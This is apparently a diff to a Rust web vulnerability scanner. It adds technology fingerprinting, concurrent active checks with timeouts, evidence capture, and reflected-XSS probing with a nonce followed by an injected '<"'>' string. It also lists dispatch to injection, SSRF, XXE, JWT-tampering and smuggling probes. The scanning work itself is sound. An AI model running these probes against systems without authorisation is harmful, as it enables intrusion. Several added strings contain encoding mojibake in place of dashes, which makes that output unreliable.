+    list.truncate(200);
+    list
+}
+
+/// Attack-surface fingerprinting derived entirely from already-crawled page data
+/// (no extra requests): CMS/framework asset paths, JS library signatures, meta
+/// generator tags, and session-cookie naming conventions. Accumulates into a
+/// scan-wide map (technology -> first URL observed) rather than emitting a
+/// finding per page.
+fn detect_tech_signals(
+    page: &PageSnapshot,
+    detected: &mut std::collections::BTreeMap<String, String>,
+) {
+    let body_lower = page.body.to_lowercase();
+
+    let mut record = |name: String| {
+        detected.entry(name).or_insert_with(|| page.url.to_string());
+    };
+
+    if let Some(server) = header_value(&page.headers, "server") {
+        if !server.trim().is_empty() {
+            record(format!("Server: {server}"));
+        }
+    }
+    if let Some(powered) = header_value(&page.headers, "x-powered-by") {
+        if !powered.trim().is_empty() {
+            record(format!("X-Powered-By: {powered}"));
+        }
+    }
+
+    if let Some(gen_idx) = body_lower.find("name=\"generator\"") {
+        let window_end = (gen_idx + 300).min(body_lower.len());
+        let window = &body_lower[gen_idx..window_end];
+        if let Some(c_idx) = window.find("content=") {
+            let after = &window[c_idx + 8..];
+            if let Some(quote) = after.chars().next().filter(|c| *c == '"' || *c == '\'') {
+                if let Some(end_rel) = after[quote.len_utf8()..].find(quote) {
+                    let value = after[quote.len_utf8()..quote.len_utf8() + end_rel].trim();
+                    if !value.is_empty() {
+                        record(format!("Generator: {value}"));
+                    }
+                }
+            }
+        }
+    }
+
+    let path_sigs: &[(&str, &str)] = &[
+        ("/wp-content/", "WordPress"),
+        ("/wp-includes/", "WordPress"),
+        ("wp-json", "WordPress (REST API)"),
+        ("/sites/default/", "Drupal"),
+        ("/media/com_", "Joomla"),
+        ("/_next/", "Next.js"),
+        ("/static/js/main.", "Create React App"),
+        ("/umbraco/", "Umbraco"),
+        ("/typo3", "TYPO3"),
+        ("cdn.shopify.com", "Shopify"),
+        ("/cgi-bin/", "CGI"),
+    ];
+    for (sig, name) in path_sigs {
+        if body_lower.contains(sig) {
+            record((*name).to_string());
+        }
+    }
+
+    let js_sigs: &[(&str, &str)] = &[
+        ("react-dom", "React"),
+        ("ng-version", "Angular"),
+        ("vue.js", "Vue.js"),
+        ("__next_data__", "Next.js"),
+        ("jquery", "jQuery"),
+        ("bootstrap", "Bootstrap"),
+        ("laravel", "Laravel"),
+    ];
+    for (sig, name) in js_sigs {
+        if body_lower.contains(sig) {
+            record((*name).to_string());
+        }
+    }
+
+    if let Some(set_cookie) = header_value(&page.headers, "set-cookie") {
+        let cookie_lower = set_cookie.to_lowercase();
+        let cookie_sigs: &[(&str, &str)] = &[
+            ("phpsessid", "PHP"),
+            ("jsessionid", "Java (JSP/Servlet)"),
+            ("laravel_session", "Laravel"),
+            ("connect.sid", "Express/Node.js"),
+            ("asp.net_sessionid", "ASP.NET"),
+            ("django", "Django"),
+        ];
+        for (sig, name) in cookie_sigs {
+            if cookie_lower.contains(sig) {
+                record((*name).to_string());
+            }
+        }
+    }
 }
 
 fn check_missing_header(page: &PageSnapshot, rule: &Rule, findings: &mut Vec<ScanFinding>) {
@@ -798,9 +1730,9 @@ fn check_cors_wildcard(page: &PageSnapshot, rule: &Rule, findings: &mut Vec<Scan
         .map(|v| v.trim().eq_ignore_ascii_case("true"))
         .unwrap_or(false);
     let evidence = if with_creds {
-        "Access-Control-Allow-Origin: * combined with Access-Control-Allow-Credentials: true — any origin can make credentialed cross-origin requests.".to_string()
+        "Access-Control-Allow-Origin: * combined with Access-Control-Allow-Credentials: true Ã¢â‚¬â€ any origin can make credentialed cross-origin requests.".to_string()
     } else {
-        "Access-Control-Allow-Origin: * — any origin may read this response.".to_string()
+        "Access-Control-Allow-Origin: * Ã¢â‚¬â€ any origin may read this response.".to_string()
     };
     findings.push(finding(rule, &page.url, None, "response header", evidence));
 }
@@ -826,7 +1758,7 @@ fn check_session_in_url(page: &PageSnapshot, rule: &Rule, findings: &mut Vec<Sca
                 &page.url,
                 Some(key.to_string()),
                 "url query parameter",
-                format!("Session identifier '{key}' transmitted in URL — visible in access logs, Referer headers, and browser history."),
+                format!("Session identifier '{key}' transmitted in URL Ã¢â‚¬â€ visible in access logs, Referer headers, and browser history."),
             ));
             return;
         }
@@ -864,7 +1796,7 @@ fn check_cache_no_store(page: &PageSnapshot, rule: &Rule, findings: &mut Vec<Sca
         let evidence = if cc.is_empty() {
             "Cache-Control header absent on page with authenticated content.".to_string()
         } else {
-            format!("Cache-Control: {cc} — does not include no-store or private.")
+            format!("Cache-Control: {cc} Ã¢â‚¬â€ does not include no-store or private.")
         };
         findings.push(finding(
             rule,
@@ -950,222 +1882,254 @@ fn find_private_ip_in_body(body: &str) -> Option<(String, String)> {
     None
 }
 
-async fn run_active_checks(
-    client: &Client,
-    base_url: &Url,
-    crawled_urls: &[Url],
-    form_actions: &[Url],
-    rules: &RuleSet,
+struct ActiveCheckContext<'a> {
+    client: &'a Client,
+    base_url: &'a Url,
+    crawled_urls: &'a [Url],
+    form_actions: &'a [Url],
+    form_probes: &'a [FormProbe],
+    rules: &'a RuleSet,
     max_body_bytes: usize,
-) -> Vec<ScanFinding> {
-    let active_rules: Vec<&Rule> = rules
+    active_rule_timeout_secs: u64,
+    pages_total: usize,
+    has_auth_context: bool,
+}
+
+/// How many active rules run concurrently. Kept lower than the crawl's
+/// concurrency (8) since each active rule can itself issue dozens of requests
+/// against the target, so this bounds the worst-case simultaneous request burst.
+const ACTIVE_CHECK_CONCURRENCY: usize = 4;
+
+async fn run_active_checks<F, Fut>(
+    context: ActiveCheckContext<'_>,
+    mut on_progress: F,
+) -> Vec<ScanFinding>
+where
+    F: FnMut(ScanProgressEvent) -> Fut,
+    Fut: Future<Output = ()>,
+{
+    let active_rules: Vec<&Rule> = context
+        .rules
         .rules
         .iter()
         .filter(|rule| rule.enabled && rule.mode == RuleMode::Active)
         .collect();
+    let total = active_rules.len();
+    let timeout_secs = context.active_rule_timeout_secs.max(5);
+    let mut findings = Vec::new();
 
-    type CheckFuture<'a> =
-        std::pin::Pin<Box<dyn std::future::Future<Output = Vec<ScanFinding>> + Send + 'a>>;
+    if total == 0 {
+        return findings;
+    }
 
-    let check_futs: Vec<CheckFuture<'_>> = active_rules
+    let client = context.client;
+    let base_url = context.base_url;
+    let crawled_urls = context.crawled_urls;
+    let form_actions = context.form_actions;
+    let form_probes = context.form_probes;
+    let max_body_bytes = context.max_body_bytes;
+    let has_auth_context = context.has_auth_context;
+
+    type ActiveRuleTask<'a> = futures::future::BoxFuture<
+        'a,
+        (
+            String,
+            String,
+            std::result::Result<Vec<ScanFinding>, tokio::time::error::Elapsed>,
+        ),
+    >;
+
+    // Built as an explicit Vec of boxed futures (rather than `.map(closure)`)
+    // to sidestep an HRTB inference issue where a closure returning a future
+    // that borrows its argument fails to type-check as generally as needed.
+    let task_futures: Vec<ActiveRuleTask<'_>> = active_rules
         .into_iter()
-        .map(|rule| -> CheckFuture<'_> {
-            match rule.check.as_str() {
-                "well_known_exposure" => {
-                    Box::pin(check_well_known_exposures(client, base_url, rule, max_body_bytes))
-                }
-                "robots_sensitive_paths" => Box::pin(async move {
-                    check_robots(client, base_url, rule, max_body_bytes)
-                        .await
-                        .into_iter()
-                        .collect()
-                }),
-                "security_txt" => Box::pin(async move {
-                    check_security_txt(client, base_url, rule, max_body_bytes)
-                        .await
-                        .into_iter()
-                        .collect()
-                }),
-                "http_method_probe" => Box::pin(check_http_methods(client, base_url, rule)),
-                "cors_origin_reflect" => Box::pin(async move {
-                    check_cors_reflect(client, base_url, rule)
-                        .await
-                        .into_iter()
-                        .collect()
-                }),
-                "open_redirect_probe" => Box::pin(async move {
-                    check_open_redirect(client, base_url, crawled_urls, rule)
-                        .await
-                        .into_iter()
-                        .collect()
-                }),
-                "sql_error_probe" => Box::pin(check_sql_error_probe(
-                    client,
-                    base_url,
-                    crawled_urls,
-                    rule,
-                    max_body_bytes,
-                )),
-                "reflected_xss_probe" => Box::pin(check_reflected_xss(
-                    client,
-                    base_url,
-                    crawled_urls,
-                    rule,
-                    max_body_bytes,
-                )),
-                "path_traversal_probe" => Box::pin(check_path_traversal(
-                    client,
-                    base_url,
-                    crawled_urls,
-                    rule,
-                    max_body_bytes,
-                )),
-                "ssrf_probe" => Box::pin(check_ssrf(
-                    client,
-                    base_url,
-                    crawled_urls,
-                    rule,
-                    max_body_bytes,
-                )),
-                "xxe_probe" => Box::pin(check_xxe(
-                    client,
-                    base_url,
-                    crawled_urls,
-                    rule,
-                    max_body_bytes,
-                )),
-                "idor_probe" => Box::pin(check_idor(client, crawled_urls, rule, max_body_bytes)),
-                "rate_limit_probe" => {
-                    Box::pin(check_rate_limiting(client, base_url, crawled_urls, rule))
-                }
-                "cmd_injection_probe" => Box::pin(check_cmd_injection(
-                    client,
-                    base_url,
-                    crawled_urls,
-                    rule,
-                    max_body_bytes,
-                )),
-                "ssti_probe" => Box::pin(check_ssti(
-                    client,
-                    base_url,
-                    crawled_urls,
-                    rule,
-                    max_body_bytes,
-                )),
-                "stored_xss_probe" => Box::pin(check_stored_xss(
-                    client,
-                    base_url,
-                    crawled_urls,
-                    form_actions,
-                    rule,
-                    max_body_bytes,
-                )),
-                "jwt_weak_probe" => Box::pin(check_jwt_weak(
-                    client,
-                    base_url,
-                    crawled_urls,
-                    rule,
-                    max_body_bytes,
-                )),
-                "graphql_probe" => {
-                    Box::pin(check_graphql(client, base_url, rule, max_body_bytes))
-                }
-                "backup_file_probe" => {
-                    Box::pin(check_backup_files(client, base_url, rule, max_body_bytes))
-                }
-                "nosql_inject_probe" => Box::pin(check_nosql_inject(
-                    client,
-                    base_url,
-                    crawled_urls,
-                    rule,
-                    max_body_bytes,
-                )),
-                "crlf_inject_probe" => {
-                    Box::pin(check_crlf_inject(client, base_url, crawled_urls, rule))
-                }
-                "host_header_inject_probe" => Box::pin(check_host_header_inject(
-                    client,
-                    base_url,
-                    rule,
-                    max_body_bytes,
-                )),
-                "ssi_inject_probe" => Box::pin(check_ssi_inject(
-                    client,
-                    base_url,
-                    crawled_urls,
-                    rule,
-                    max_body_bytes,
-                )),
-                "ldap_inject_probe" => Box::pin(check_ldap_inject(
-                    client,
-                    base_url,
-                    crawled_urls,
-                    rule,
-                    max_body_bytes,
-                )),
-                "default_creds_probe" => {
-                    Box::pin(check_default_creds(client, base_url, rule, max_body_bytes))
-                }
-                "el_inject_probe" => Box::pin(check_el_inject(
-                    client,
-                    base_url,
-                    crawled_urls,
-                    rule,
-                    max_body_bytes,
-                )),
-                "cors_null_probe" => {
-                    Box::pin(check_cors_null_active(client, base_url, crawled_urls, rule))
-                }
-                "verb_tamper_probe" => {
-                    Box::pin(check_verb_tamper(client, base_url, crawled_urls, rule))
-                }
-                "file_upload_probe" => Box::pin(check_file_upload(
-                    client,
-                    base_url,
-                    crawled_urls,
-                    form_actions,
-                    rule,
-                    max_body_bytes,
-                )),
-                "prototype_pollution_probe" => Box::pin(check_prototype_pollution(
-                    client,
-                    base_url,
-                    crawled_urls,
-                    rule,
-                    max_body_bytes,
-                )),
-                "http_smuggling_probe" => Box::pin(check_http_smuggling(client, base_url, rule)),
-                "path_auth_bypass_probe" => {
-                    Box::pin(check_path_auth_bypass(client, base_url, rule, max_body_bytes))
-                }
-                "mass_assignment_probe" => Box::pin(check_mass_assignment(
-                    client,
-                    base_url,
-                    crawled_urls,
-                    form_actions,
-                    rule,
-                    max_body_bytes,
-                )),
-                "jwt_role_tamper_probe" => Box::pin(check_jwt_role_tamper(
-                    client,
-                    base_url,
-                    crawled_urls,
-                    rule,
-                    max_body_bytes,
-                )),
-                _ => Box::pin(std::future::ready(vec![])),
-            }
+        .map(|rule| {
+            let check_name = rule.check.clone();
+            let rule_title = rule.title.clone();
+            Box::pin(async move {
+                let result = timeout(
+                    Duration::from_secs(timeout_secs),
+                    run_active_rule(
+                        client,
+                        base_url,
+                        crawled_urls,
+                        form_actions,
+                        form_probes,
+                        rule,
+                        max_body_bytes,
+                        has_auth_context,
+                    ),
+                )
+                .await;
+                (check_name, rule_title, result)
+            }) as futures::future::BoxFuture<'_, _>
         })
         .collect();
 
-    futures::future::join_all(check_futs)
-        .await
-        .into_iter()
-        .flatten()
-        .collect()
+    let mut stream = stream::iter(task_futures).buffer_unordered(ACTIVE_CHECK_CONCURRENCY);
+
+    let mut completed = 0usize;
+    while let Some((check_name, rule_title, result)) = stream.next().await {
+        completed += 1;
+        match result {
+            Ok(mut rule_findings) => findings.append(&mut rule_findings),
+            Err(_) => {
+                tracing::warn!(
+                    check = %check_name,
+                    rule = %rule_title,
+                    timeout_secs,
+                    "active check timed out"
+                );
+            }
+        }
+
+        on_progress(ScanProgressEvent {
+            phase: format!("active:{check_name}"),
+            percent: active_rule_percent(completed, total),
+            pages_seen: context.crawled_urls.len(),
+            pages_total: context.pages_total,
+            message: format!("Active check {completed}/{total}: {check_name}"),
+        })
+        .await;
+    }
+
+    findings
 }
 
+fn active_rule_percent(current: usize, total: usize) -> i32 {
+    let total = total.max(1);
+    (75 + (((current as f32 / total as f32) * 18.0).round() as i32)).clamp(75, 93)
+}
 
+async fn run_active_rule(
+    client: &Client,
+    base_url: &Url,
+    crawled_urls: &[Url],
+    form_actions: &[Url],
+    form_probes: &[FormProbe],
+    rule: &Rule,
+    max_body_bytes: usize,
+    has_auth_context: bool,
+) -> Vec<ScanFinding> {
+    match rule.check.as_str() {
+        "well_known_exposure" => {
+            check_well_known_exposures(client, base_url, rule, max_body_bytes).await
+        }
+        "robots_sensitive_paths" => check_robots(client, base_url, rule, max_body_bytes)
+            .await
+            .into_iter()
+            .collect(),
+        "security_txt" => check_security_txt(client, base_url, rule, max_body_bytes)
+            .await
+            .into_iter()
+            .collect(),
+        "http_method_probe" => check_http_methods(client, base_url, rule).await,
+        "cors_origin_reflect" => check_cors_reflect(client, base_url, rule)
+            .await
+            .into_iter()
+            .collect(),
+        "open_redirect_probe" => check_open_redirect(client, base_url, crawled_urls, rule)
+            .await
+            .into_iter()
+            .collect(),
+        "sql_error_probe" => {
+            check_sql_error_probe(client, base_url, crawled_urls, rule, max_body_bytes).await
+        }
+        "reflected_xss_probe" => {
+            check_reflected_xss(
+                client,
+                base_url,
+                crawled_urls,
+                form_probes,
+                rule,
+                max_body_bytes,
+            )
+            .await
+        }
+        "path_traversal_probe" => {
+            check_path_traversal(client, base_url, crawled_urls, rule, max_body_bytes).await
+        }
+        "ssrf_probe" => check_ssrf(client, base_url, crawled_urls, rule, max_body_bytes).await,
+        "xxe_probe" => check_xxe(client, base_url, crawled_urls, rule, max_body_bytes).await,
+        "idor_probe" => {
+            check_idor(client, crawled_urls, rule, max_body_bytes, has_auth_context).await
+        }
+        "rate_limit_probe" => check_rate_limiting(client, base_url, crawled_urls, rule).await,
+        "cmd_injection_probe" => {
+            check_cmd_injection(client, base_url, crawled_urls, rule, max_body_bytes).await
+        }
+        "ssti_probe" => check_ssti(client, base_url, crawled_urls, rule, max_body_bytes).await,
+        "stored_xss_probe" => {
+            check_stored_xss(
+                client,
+                base_url,
+                crawled_urls,
+                form_actions,
+                rule,
+                max_body_bytes,
+            )
+            .await
+        }
+        "jwt_weak_probe" => {
+            check_jwt_weak(client, base_url, crawled_urls, rule, max_body_bytes).await
+        }
+        "graphql_probe" => check_graphql(client, base_url, rule, max_body_bytes).await,
+        "backup_file_probe" => check_backup_files(client, base_url, rule, max_body_bytes).await,
+        "nosql_inject_probe" => {
+            check_nosql_inject(client, base_url, crawled_urls, rule, max_body_bytes).await
+        }
+        "crlf_inject_probe" => check_crlf_inject(client, base_url, crawled_urls, rule).await,
+        "host_header_inject_probe" => {
+            check_host_header_inject(client, base_url, rule, max_body_bytes).await
+        }
+        "ssi_inject_probe" => {
+            check_ssi_inject(client, base_url, crawled_urls, rule, max_body_bytes).await
+        }
+        "ldap_inject_probe" => {
+            check_ldap_inject(client, base_url, crawled_urls, rule, max_body_bytes).await
+        }
+        "default_creds_probe" => check_default_creds(client, base_url, rule, max_body_bytes).await,
+        "el_inject_probe" => {
+            check_el_inject(client, base_url, crawled_urls, rule, max_body_bytes).await
+        }
+        "cors_null_probe" => check_cors_null_active(client, base_url, crawled_urls, rule).await,
+        "verb_tamper_probe" => check_verb_tamper(client, base_url, crawled_urls, rule).await,
+        "file_upload_probe" => {
+            check_file_upload(
+                client,
+                base_url,
+                crawled_urls,
+                form_actions,
+                rule,
+                max_body_bytes,
+            )
+            .await
+        }
+        "prototype_pollution_probe" => {
+            check_prototype_pollution(client, base_url, crawled_urls, rule, max_body_bytes).await
+        }
+        "http_smuggling_probe" => check_http_smuggling(client, base_url, rule).await,
+        "path_auth_bypass_probe" => {
+            check_path_auth_bypass(client, base_url, rule, max_body_bytes).await
+        }
+        "mass_assignment_probe" => {
+            check_mass_assignment(
+                client,
+                base_url,
+                crawled_urls,
+                form_actions,
+                rule,
+                max_body_bytes,
+            )
+            .await
+        }
+        "jwt_role_tamper_probe" => {
+            check_jwt_role_tamper(client, base_url, crawled_urls, rule, max_body_bytes).await
+        }
+        _ => vec![],
+    }
+}
 
 async fn check_well_known_exposures(
     client: &Client,
@@ -1197,7 +2161,7 @@ async fn check_well_known_exposures(
         let body = String::from_utf8_lossy(&bytes[..bytes.len().min(max_body_bytes)]).to_string();
 
         if status.is_success() && exposure_signal(path, &body, &headers) {
-            findings.push(finding(
+            let mut exposure = finding(
                 rule,
                 &url,
                 Some(path.to_string()),
@@ -1206,7 +2170,17 @@ async fn check_well_known_exposures(
                     "GET {path} returned {} and matched sensitive-file signatures.",
                     status.as_u16()
                 ),
-            ));
+            );
+            set_http_evidence(
+                &mut exposure,
+                "GET",
+                &url,
+                None,
+                status.as_u16(),
+                &headers,
+                &body,
+            );
+            findings.push(exposure);
         }
     }
 
@@ -1221,24 +2195,37 @@ async fn check_robots(
 ) -> Option<ScanFinding> {
     let url = base_url.join("/robots.txt").ok()?;
     let response = client.get(url.clone()).send().await.ok()?;
+    let status = response.status().as_u16();
+    let headers = response.headers().clone();
     if !response.status().is_success() {
         return None;
     }
 
     let bytes = response.bytes().await.ok()?;
-    let body = String::from_utf8_lossy(&bytes[..bytes.len().min(max_body_bytes)]).to_lowercase();
+    let body_str = String::from_utf8_lossy(&bytes[..bytes.len().min(max_body_bytes)]).to_string();
+    let body = body_str.to_lowercase();
     let sensitive = [
         "/admin", "/backup", "/config", "/private", "/.git", "/db", "/sql",
     ];
     let matched = sensitive.iter().find(|needle| body.contains(*needle))?;
 
-    Some(finding(
+    let mut robots_finding = finding(
         rule,
         &url,
         Some((*matched).to_string()),
         "active probe",
         format!("robots.txt references a potentially sensitive path containing {matched}."),
-    ))
+    );
+    set_http_evidence(
+        &mut robots_finding,
+        "GET",
+        &url,
+        None,
+        status,
+        &headers,
+        &body_str,
+    );
+    Some(robots_finding)
 }
 
 async fn check_security_txt(
@@ -1249,22 +2236,34 @@ async fn check_security_txt(
 ) -> Option<ScanFinding> {
     let url = base_url.join("/.well-known/security.txt").ok()?;
     let response = client.get(url.clone()).send().await.ok()?;
+    let status = response.status().as_u16();
+    let headers = response.headers().clone();
+    let mut body = String::new();
     if response.status().is_success() {
         let bytes = response.bytes().await.ok()?;
-        let body =
-            String::from_utf8_lossy(&bytes[..bytes.len().min(max_body_bytes)]).to_lowercase();
-        if body.contains("contact:") {
+        body = String::from_utf8_lossy(&bytes[..bytes.len().min(max_body_bytes)]).to_string();
+        if body.to_lowercase().contains("contact:") {
             return None;
         }
     }
 
-    Some(finding(
+    let mut security_txt_finding = finding(
         rule,
         &url,
         Some("/.well-known/security.txt".to_string()),
         "active probe",
         "No valid security.txt contact metadata was detected.".to_string(),
-    ))
+    );
+    set_http_evidence(
+        &mut security_txt_finding,
+        "GET",
+        &url,
+        None,
+        status,
+        &headers,
+        &body,
+    );
+    Some(security_txt_finding)
 }
 
 async fn check_http_methods(client: &Client, base_url: &Url, rule: &Rule) -> Vec<ScanFinding> {
@@ -1278,14 +2277,24 @@ async fn check_http_methods(client: &Client, base_url: &Url, rule: &Rule) -> Vec
         .send()
         .await
     {
-        if response.status().as_u16() == 200 {
+        let status = response.status().as_u16();
+        let headers = response.headers().clone();
+        let body = response_text(response, 2000).await;
+        if status == 200 {
             findings.push(finding(
                 rule,
                 base_url,
                 Some("TRACE".to_string()),
                 "active probe",
-                format!("TRACE {base_url} returned HTTP 200 — enables Cross-Site Tracing (XST)."),
+                format!(
+                    "TRACE {base_url} returned HTTP 200 Ã¢â‚¬â€ enables Cross-Site Tracing (XST)."
+                ),
             ));
+        }
+        if status == 200 {
+            if let Some(finding) = findings.last_mut() {
+                set_http_evidence(finding, "TRACE", base_url, None, status, &headers, &body);
+            }
         }
     }
 
@@ -1294,7 +2303,9 @@ async fn check_http_methods(client: &Client, base_url: &Url, rule: &Rule) -> Vec
         .send()
         .await
     {
-        if let Some(allow) = header_value(response.headers(), "allow") {
+        let status = response.status().as_u16();
+        let headers = response.headers().clone();
+        if let Some(allow) = header_value(&headers, "allow") {
             let upper = allow.to_uppercase();
             let dangerous: Vec<&str> = ["PUT", "DELETE", "CONNECT"]
                 .iter()
@@ -1302,16 +2313,20 @@ async fn check_http_methods(client: &Client, base_url: &Url, rule: &Rule) -> Vec
                 .filter(|m| upper.contains(m))
                 .collect();
             if !dangerous.is_empty() {
+                let body = response_text(response, 2000).await;
                 findings.push(finding(
                     rule,
                     base_url,
                     Some("Allow".to_string()),
                     "active probe",
                     format!(
-                        "OPTIONS returned Allow: {allow} — dangerous methods present: {}.",
+                        "OPTIONS returned Allow: {allow} Ã¢â‚¬â€ dangerous methods present: {}.",
                         dangerous.join(", ")
                     ),
                 ));
+                if let Some(finding) = findings.last_mut() {
+                    set_http_evidence(finding, "OPTIONS", base_url, None, status, &headers, &body);
+                }
             }
         }
     }
@@ -1328,16 +2343,19 @@ async fn check_cors_reflect(client: &Client, base_url: &Url, rule: &Rule) -> Opt
         .await
         .ok()?;
 
-    let acao = header_value(response.headers(), "access-control-allow-origin")?;
+    let status = response.status().as_u16();
+    let headers = response.headers().clone();
+    let acao = header_value(&headers, "access-control-allow-origin")?;
     if !acao.trim().eq_ignore_ascii_case(probe_origin) {
         return None;
     }
 
-    let with_creds = header_value(response.headers(), "access-control-allow-credentials")
+    let with_creds = header_value(&headers, "access-control-allow-credentials")
         .map(|v| v.trim().eq_ignore_ascii_case("true"))
         .unwrap_or(false);
 
-    Some(finding(
+    let body = response_text(response, 2000).await;
+    let mut cors_finding = finding(
         rule,
         base_url,
         None,
@@ -1345,15 +2363,18 @@ async fn check_cors_reflect(client: &Client, base_url: &Url, rule: &Rule) -> Opt
         format!(
             "Probe origin ({probe_origin}) reflected in ACAO: {acao}{}.",
             if with_creds {
-                " with ACAC: true — credential leakage risk"
+                " with ACAC: true Ã¢â‚¬â€ credential leakage risk"
             } else {
                 ""
             }
         ),
-    ))
+    );
+    cors_finding.evidence_request = Some(format!("GET {base_url}\nOrigin: {probe_origin}"));
+    cors_finding.evidence_response = Some(format_probe_response(status, &headers, &body, 2000));
+    Some(cors_finding)
 }
 
-// ── Reflected XSS probe ──────────────────────────────────────────────────────
+// Ã¢â€â‚¬Ã¢â€â‚¬ Reflected XSS probe Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬
 
 fn build_probe_url(
     base: &Url,
@@ -1376,10 +2397,76 @@ fn build_probe_url(
     url
 }
 
+fn append_common_param_cases(
+    cases: &mut Vec<ProbeCase>,
+    base_url: &Url,
+    crawled_urls: &[Url],
+    params: &[&str],
+    max_route_pages: usize,
+    max_params_per_page: usize,
+) {
+    let mut seen_routes = HashSet::new();
+    for url in crawled_urls {
+        if cases.len() >= 120 || seen_routes.len() >= max_route_pages {
+            break;
+        }
+        if !is_likely_dynamic_probe_target(url, base_url) {
+            continue;
+        }
+        let mut clean_url = url.clone();
+        clean_url.set_query(None);
+        clean_url.set_fragment(None);
+        if !seen_routes.insert(clean_url.to_string()) {
+            continue;
+        }
+        for param in params.iter().take(max_params_per_page) {
+            cases.push((clean_url.clone(), vec![], (*param).to_string()));
+        }
+    }
+
+    for param in params {
+        cases.push((base_url.clone(), vec![], (*param).to_string()));
+    }
+
+    dedupe_probe_cases(cases);
+}
+
+fn is_likely_dynamic_probe_target(url: &Url, base_url: &Url) -> bool {
+    if !same_origin(url, base_url) || !should_crawl_url(url) {
+        return false;
+    }
+    let path = url.path().trim_end_matches('/').to_lowercase();
+    if path.is_empty() || path == base_url.path().trim_end_matches('/').to_lowercase() {
+        return false;
+    }
+    if path.contains('.') && !path.ends_with(".php") && !path.ends_with(".aspx") {
+        return false;
+    }
+    let dynamic_words = [
+        "api", "search", "find", "query", "filter", "product", "item", "user", "account",
+        "profile", "order", "cart", "checkout", "admin", "login", "auth", "callback", "redirect",
+        "download", "file", "view", "page", "article", "post", "category",
+    ];
+    dynamic_words.iter().any(|word| path.contains(word)) || url.query().is_some()
+}
+
+fn dedupe_probe_cases(cases: &mut Vec<ProbeCase>) {
+    let mut seen = HashSet::new();
+    cases.retain(|(url, pairs, key)| {
+        let pairs_key = pairs
+            .iter()
+            .map(|(k, v)| format!("{k}={v}"))
+            .collect::<Vec<_>>()
+            .join("&");
+        seen.insert(format!("{}|{}|{}", url, pairs_key, key))
+    });
+}
+
 async fn check_reflected_xss(
     client: &Client,
     base_url: &Url,
     crawled_urls: &[Url],
+    form_probes: &[FormProbe],
     rule: &Rule,
     max_body_bytes: usize,
 ) -> Vec<ScanFinding> {
@@ -1388,7 +2475,7 @@ async fn check_reflected_xss(
 
     // Build test cases: (page_url, orig_pairs, param_to_probe)
     // Crawled URLs with real query params first, then generic params on base URL
-    let mut cases: Vec<(Url, Vec<(String, String)>, String)> = Vec::new();
+    let mut cases: Vec<ProbeCase> = Vec::new();
 
     for url in crawled_urls {
         let pairs: Vec<(String, String)> = url
@@ -1400,8 +2487,7 @@ async fn check_reflected_xss(
         }
     }
 
-    // Fallback: inject into common param names on the base URL
-    for param in &[
+    let common_params = [
         "q",
         "search",
         "query",
@@ -1437,12 +2523,12 @@ async fn check_reflected_xss(
         "filter",
         "sort",
         "type",
-    ] {
-        cases.push((base_url.clone(), vec![], (*param).to_string()));
-    }
+    ];
+    append_common_param_cases(&mut cases, base_url, crawled_urls, &common_params, 10, 6);
+    cases.truncate(80);
 
     'outer: for (url, orig_pairs, probe_key) in &cases {
-        // ── Step 1: confirm reflection with a safe nonce ──────────────────
+        // Ã¢â€â‚¬Ã¢â€â‚¬ Step 1: confirm reflection with a safe nonce Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬
         let nonce_val = format!("{nonce}{probe_key}");
         let nonce_url = build_probe_url(url, orig_pairs, probe_key, &nonce_val);
 
@@ -1467,17 +2553,19 @@ async fn check_reflected_xss(
             continue;
         }
 
-        // ── Step 2: probe with dangerous chars, check if unescaped ───────
+        // Ã¢â€â‚¬Ã¢â€â‚¬ Step 2: probe with dangerous chars, check if unescaped Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬
         let xss_val = format!("{nonce}<\"'>");
         let xss_url = build_probe_url(url, orig_pairs, probe_key, &xss_val);
+        let xss_url_str = xss_url.to_string();
 
         let Ok(r2) = client.get(xss_url).send().await else {
             continue;
         };
+        let status2 = r2.status().as_u16();
         let Ok(b2) = r2.bytes().await else { continue };
         let body2 = String::from_utf8_lossy(&b2[..b2.len().min(max_body_bytes)]);
 
-        // Unescaped '<' means HTML injection → XSS
+        // Unescaped '<' means HTML injection Ã¢â€ â€™ XSS
         let raw_lt = format!("{nonce}<");
         let safe_lt = format!("{nonce}&lt;");
         if body2.contains(raw_lt.as_str()) && !body2.contains(safe_lt.as_str()) {
@@ -1487,14 +2575,18 @@ async fn check_reflected_xss(
             findings.push(finding(
                 rule, url, Some(probe_key.clone()), "active probe",
                 format!(
-                    "Parameter '{probe_key}' reflects unescaped '<' in HTML — XSS injection likely: ...{}...",
+                    "Parameter '{probe_key}' reflects unescaped '<' in HTML Ã¢â‚¬â€ XSS injection likely: ...{}...",
                     sample(&body2[start..end], 200)
                 ),
             ));
+            if let Some(f) = findings.last_mut() {
+                f.evidence_request = Some(format!("GET {xss_url_str}"));
